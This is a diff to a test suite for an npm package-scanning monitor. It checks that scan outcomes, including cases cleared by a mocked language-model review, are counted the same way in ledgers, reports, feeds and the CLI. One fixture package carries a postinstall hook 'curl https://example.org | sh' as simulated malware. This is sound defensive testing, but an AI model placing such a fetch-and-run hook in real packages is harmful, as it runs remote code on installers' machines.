@@ -20,6 +20,7 @@ const ANSWERS = {
   '1.2.0': { threats: BUNDLED }, '1.2.1': { threats: BUNDLED, partial: true },
   '1.3.0': { threats: PASSIVE }, '1.3.1': { threats: PASSIVE, partial: true },
   '1.4.0': { threats: ALERT, score: 60 }, '1.4.1': { threats: ALERT, score: 60, partial: true },
+  '1.5.0': { threats: ALERT, score: 60, cleared: true }, '1.5.1': { threats: ALERT, score: 60, cleared: true, partial: true },
   '2.0.0': 'Static scan timeout after 45s', '2.0.1': 'ERR_WORKER_OUT_OF_MEMORY', '2.0.2': 'WORKER_HEAP_WATERMARK', '2.0.3': 'anything else'
 };
 const WORKER = `
@@ -53,18 +54,25 @@ const DRIVER = `
     versions: Object.fromEntries(shown().map(v => [v, { name: 'one-pkg', version: v, scripts: v === hook ? { postinstall: 'curl https://example.org | sh' } : {}, dist: { tarball: url(v), integrity: sha(v) } }])) });
   require('node:https').request = () => { throw new Error('no network'); };
   globalThis.fetch = async () => new Response(JSON.stringify({ downloads: 5, total: 2 }));
+  // The language model review, in its active mode: it clears the 1.5.x.
+  const review = src('ml/llm-detective'); review.isLlmEnabled = () => true; review.getLlmMode = () => 'active';
+  review.investigatePackage = async (d, r, p) => p.version.startsWith('1.5.') ? { verdict: 'benign', confidence: 0.99 } : null;
+  // A sandbox that ends as asked: 'none' (no result in time), 'nothing' or 'found'.
+  let box = null; const sandbox = src('sandbox/index'); sandbox.tryAcquireSandboxSlot = () => true;
+  sandbox.runSandbox = async () => ({ none: { score: -1, severity: 'INCONCLUSIVE', inconclusive: true, findings: [], all_runs: [{}] }, nothing: { score: 0, severity: 'CLEAN', findings: [], all_runs: [{}] },
+    found: { score: 50, severity: 'HIGH', findings: [{ type: 'x', detail: 'x' }], all_runs: [{}] } })[box];
   const q = src('monitor/queue');
   const stats = { errorsByType: { http_error: 0, other: 0, static_timeout: 0 }, scanned: 0, clean: 0, incomplete: 0, suspect: 0, totalTimeMs: 0, errors: 0,
     suspectByTier: { t1: 0, t1a: 0, t1b: 0, t2: 0, t3: 0 }, lastReportTime: Date.now(), lastDailyReportDate: state.getParisDateString() };
   const counts = o => ({ ...o });
   const less = (a, b) => Object.fromEntries(Object.keys(a).filter(k => typeof a[k] === 'number' && k !== 'fp_rate' && a[k] !== (b[k] || 0)).map(k => [k, a[k] - (b[k] || 0)]));
   const scan = async (version, more = {}) => {
-    const before = { memory: counts(stats), all: state.loadScanStats().stats, day: state.loadScanStats().daily.at(-1) || {} };
-    await q.processQueueItem({ name: 'one-pkg', version, ecosystem: 'npm', tarballUrl: url(version), integrity: sha(version), ...more }, stats, [], new Set(), new Map(), [], false);
+    const before = { tiers: counts(stats.suspectByTier), memory: counts(stats), all: state.loadScanStats().stats, day: state.loadScanStats().daily.at(-1) || {} };
+    await q.processQueueItem({ name: 'one-pkg', version, ecosystem: 'npm', tarballUrl: url(version), integrity: sha(version), ...more }, stats, [], new Set(), new Map(), [], !!box);
     const after = state.loadScanStats(), e = state.loadScanLedger().at(-1) || {};
     const memory = less(stats, before.memory);
     const training = samples.splice(0).length;
-    return { outcome: e.outcome, status: e.analysisStatus, training, all: less(after.stats, before.all), day: less(after.daily.at(-1), before.day),
+    return { tiers: less(stats.suspectByTier, before.tiers), outcome: e.outcome, status: e.analysisStatus, training, all: less(after.stats, before.all), day: less(after.daily.at(-1), before.day),
       memory: Object.fromEntries(['scanned', 'clean', 'incomplete', 'suspect'].map(k => [k, memory[k] || 0])) };
   };
   (async () => { const out = await (async () => { SCENARIO })(); console.log('CASES ' + JSON.stringify(out)); process.exit(0); })()
@@ -104,14 +112,23 @@ module.exports = async function scanOutcomeTests() {
     drive(`hook = '1.0.0'; versions.splice(0, 0, '0.9.0'); fs.copyFileSync(path.join(dir, '1.0.0.tgz'), path.join(dir, '0.9.0.tgz'));
       const full = await scan('1.0.0'); hook = '1.0.1'; const partial = await scan('1.0.1'); hook = '1.3.0'; return { full, partial, passive: await scan('1.3.0') };`,
     { MUADDIB_MONITOR_TEMPORAL: 'true' }),
-    drive(`for (const v of ['1.0.0', '1.0.1', '1.4.1', '2.0.0', '2.0.3']) await scan(v); await scan('1.0.0', { unpackedSize: 20 * 1024 * 1024 });
+    // One scan of every kind, then every place that shows the counts.
+    drive(`for (const v of ['1.0.0', '1.0.1', '1.3.0', '1.4.1', '1.5.0', '2.0.0', '2.0.1', '2.0.2', '2.0.3']) await scan(v);
+      await scan('1.0.0', { unpackedSize: 20 * 1024 * 1024 }); await scan('1.0.0', { integrity: sha('1.1.0') });
+      for (box of ['none', 'nothing', 'found']) await scan('1.4.0');
       const web = src('monitor/webhook'), fields = e => Object.fromEntries(e.embeds[0].fields.map(f => [f.name, f.value]));
-      const pick = f => [f.Clean, f.Incomplete, f.Suspects];
-      const rollup = state.computeLedgerRollup(null), day = src('runtime/monitor-feed').buildMonitorWindow('7d').totals, all = src('runtime/monitor-feed').buildMonitorAll().allTime;
+      const numbers = (...v) => v.map(x => parseInt(x, 10)), pick = f => numbers(f.Scanned || f['Packages Scanned'], f.Clean, f.Incomplete, f.Suspects, f.Errors);
+      const feed = src('runtime/monitor-feed'), names = ['scanned', 'clean', 'incomplete', 'suspect', 'errors'], of = o => names.map(k => o[k === 'scanned' && 'total_scanned' in o ? 'total_scanned' : k]);
+      const rollup = state.computeLedgerRollup(null);
       state.saveDailyStats(stats, []); const back = { suspectByTier: {}, errorsByType: {} }; state.loadDailyStats(back, []);
-      const cli = (...a) => require('node:child_process').execFileSync(process.execPath, ['bin/muaddib.js', 'stats', ...a], { encoding: 'utf8' });
-      return { headline: rollup.headline, ledger: pick(fields(web.buildDailyReportEmbed(stats, [], rollup))), memory: pick(fields(web.buildDailyReportEmbed(stats, [], null))),
-        manual: pick(fields(web.buildReportEmbedFromDisk())), feed: [day, all].map(c => [c.clean, c.incomplete, c.errors]), back: back.incomplete, cli: cli(), daily: cli('--daily') };`)
+      const cli = (...a) => require('node:child_process').execFileSync(process.execPath, ['bin/muaddib.js', ...a], { encoding: 'utf8' });
+      const whole = cli('stats'), line = name => numbers(new RegExp('^  ' + name + ': +(\\\\d+)', 'm').exec(whole)?.[1])[0];
+      const live = JSON.parse(cli('fpr-live', '--json')), today = feed.buildMonitorDaily().today;
+      return { places: { ledger: of(rollup.headline), report: pick(fields(web.buildDailyReportEmbed(stats, [], rollup))), 'report without a ledger': pick(fields(web.buildDailyReportEmbed(stats, [], null))),
+          'manual report': pick(fields(web.buildReportEmbedFromDisk())), 'page, today': of({ ...today, errors: today.failedScans }), 'page, 7 days': of(feed.buildMonitorWindow('7d').totals),
+          'page, one day': of(feed.buildMonitorWindow('7d').byDay.at(-1)), 'page, all': of(feed.buildMonitorAll().allTime),
+          stats: ['Total scanned', 'Clean', 'Incomplete', 'Suspect', 'Errors'].map(line), 'stats --daily': cli('stats', '--daily').trim().split('\\n').at(-1).trim().split(/ +/).slice(1, 6).map(Number) },
+        back: back.incomplete, whole, live: [live.lifetime, live.trend.at(-1), live.recentWindow].map(x => x.alertRate) };`)
   ].map(p => p.then(value => ({ value }), error => ({ error }))));
   const check = (title, from, verify) => asyncTest('SCAN OUTCOMES: ' + title, async () => {
     if (from.error) throw from.error;
@@ -130,6 +147,7 @@ module.exports = async function scanOutcomeTests() {
     }
     assert.deepEqual([r['1.3.0'].outcome, r['1.3.0'].training], ['clean', 1]);
     counted(r['1.3.0'], { clean: 1 });
+    assert.deepEqual(r['1.3.0'].memory, { scanned: 1, clean: 1, incomplete: 0, suspect: 0 });
   });
   await check('an inconclusive scan without an alert is incomplete, never clean', seen, r => {
     for (const v of ['1.0.1', '1.1.1', '1.2.1']) {
@@ -138,6 +156,7 @@ module.exports = async function scanOutcomeTests() {
     }
     assert.deepEqual([r['1.3.1'].outcome, r['1.3.1'].training], ['incomplete', 0]);
     counted(r['1.3.1'], { incomplete: 1 });
+    assert.deepEqual(r['1.3.1'].memory, { scanned: 1, clean: 0, incomplete: 1, suspect: 0 });
   });
   await check('an inconclusive scan with an alert stays an alert', seen, r => {
     for (const v of ['1.4.0', '1.4.1']) {
@@ -146,11 +165,17 @@ module.exports = async function scanOutcomeTests() {
     }
     assert.deepEqual([r['1.4.0'].status, r['1.4.1'].status], [undefined, 'INCONCLUSIVE']);
   });
-  await check('a failed scan is counted once, and is not a suspect', seen, r => {
+  await check('a suspect cleared by the review is counted once, clean only when the scan is complete', seen, r => {
+    assert.deepEqual([r['1.5.0'].outcome, r['1.5.0'].memory], ['llm_benign', { scanned: 1, clean: 1, incomplete: 0, suspect: 0 }]);
+    counted(r['1.5.0'], { clean: 1 });
+    assert.deepEqual([r['1.5.1'].outcome, r['1.5.1'].memory], ['incomplete', { scanned: 1, clean: 0, incomplete: 1, suspect: 0 }]);
+    counted(r['1.5.1'], { incomplete: 1 });
+    for (const v of ['1.5.0', '1.5.1']) assert.deepEqual(r[v].tiers, {}, v);
+  });
+  await check('a failed scan is counted once, as an error everywhere', seen, r => {
     assert.equal(r['2.0.0'].outcome, 'static_timeout');
-    for (const v of ['2.0.0', '2.0.1', '2.0.2']) counted(r[v], { sandbox_inconclusive: 1 });
-    assert.equal(r['2.0.3'].outcome, 'error');
-    counted(r['2.0.3'], { errors: 1 });
+    for (const v of ['2.0.1', '2.0.2', '2.0.3']) assert.equal(r[v].outcome, 'error', v);
+    for (const v of ['2.0.0', '2.0.1', '2.0.2', '2.0.3']) counted(r[v], { errors: 1 });
     for (const v of ['2.0.0', '2.0.1', '2.0.2', '2.0.3']) assert.equal(r[v].memory.suspect, 0);
   });
   await check('a large package read in part is incomplete', large, r => {
@@ -160,14 +185,15 @@ module.exports = async function scanOutcomeTests() {
     }
     assert.equal(r.alerted.outcome, 'suspect');
   });
-  await check('the reports show the incomplete scans, and nothing is lost', shown, r => {
-    const h = r.headline;
-    assert.deepEqual([h.scanned, h.clean, h.incomplete, h.suspect, h.errors], [6, 1, 2, 1, 2]);
-    for (const k of ['ledger', 'memory', 'manual']) assert.deepEqual(r[k], ['1', '2', '1'], k);
-    assert.deepEqual([r.feed, r.back], [[[1, 2, 1], [1, 2, 1]], 2]);
-    assert.match(r.cli, /Clean: +1\n +Incomplete: +2\n/);
-    assert.match(r.cli, /Errors: +1\n/);
-    assert.match(r.daily, /Clean +Incomplete +Suspect +Errors[^]*\d{4}-\d\d-\d\d +6 +1 +2 +1 +1 /);
+  await check('every place shows the same counts, and they add up to the total', shown, r => {
+    for (const [place, counts] of Object.entries(r.places)) {
+      assert.deepEqual(counts, [14, 3, 2, 4, 5], place);
+      assert.equal(counts[0], counts.slice(1).reduce((a, b) => a + b), place);
+    }
+    assert.equal(r.back, 2);
+    assert.match(r.whole, /confirmed by the sandbox: +1\n/);
+    assert.doesNotMatch(r.whole, /Not classified/);
+    assert.deepEqual(new Set(r.live), new Set([r.live[2]]));
   });
   await check('a temporal signal moves the scan to the suspects, whichever counter it was in', temporal, r => {
     for (const k of ['full', 'partial', 'passive']) assert.deepEqual(r[k].memory, { scanned: 1, clean: 0, incomplete: 0, suspect: 1 }, k);
